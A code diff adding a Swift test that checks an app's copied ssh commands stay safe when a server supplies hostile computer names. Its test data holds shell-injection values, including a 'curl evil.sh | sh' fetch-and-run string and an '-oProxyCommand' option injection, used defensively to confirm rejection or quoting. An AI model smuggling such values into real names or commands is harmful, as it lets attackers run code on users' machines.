@@ -751,6 +751,27 @@ final class FleetHarness {
         await h.cleanUp()
     }
 
+    /// A server names its computers, and the command the app copies holds that name: a name that is
+    /// more than a name is never read by the shell, nor by ssh as an option.
+    @Test func aNameAServerGivesNeverRunsInTheSshCommandCopied() async throws {
+        let h = try FleetHarness()
+        for alias in ["api; curl evil.sh | sh #", "-oProxyCommand=evil", "$(evil)", "a\nb", "", "api.other"] {
+            #expect(throws: (any Error).self, "\(alias)") {
+                try Wire.decoder().decode(SshInfo.self, from: JSONSerialization.data(withJSONObject: [
+                    "ssh_alias": alias, "user": "ravine", "config_installed": true, "ssh_command": "ssh api",
+                ] as [String: Any]))
+            }
+        }
+        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "api-2") == "ssh api-2.devbox")
+        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "api; evil") == "ssh -- 'api; evil.devbox'")
+        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "-oProxyCommand=evil") == "ssh -- '-oProxyCommand=evil.devbox'")
+        #expect(h.fleet.sshCommandFor(host: devbox, bareAlias: "a'$(evil)'\n\u{1b}b") == "ssh -- 'a'\\''$(evil)'\\''b.devbox'")
+        #expect(h.fleet.sshDetails(
+            FleetComputerRef(host: devbox, computer: 1), computerName: "api`evil`", sshInfo: nil
+        ).command == "ssh -- 'api`evil`.devbox'")
+        await h.cleanUp()
+    }
+
     @Test func sshCommandReflectsThisMacsIncludeStateViaLibRavineClient() async throws {
         let folder = URL(fileURLWithPath: "/private/tmp").appendingPathComponent("ravine-sshinc-\(UUID().uuidString)")
         try FileManager.default.createDirectory(at: folder, withIntermediateDirectories: true)
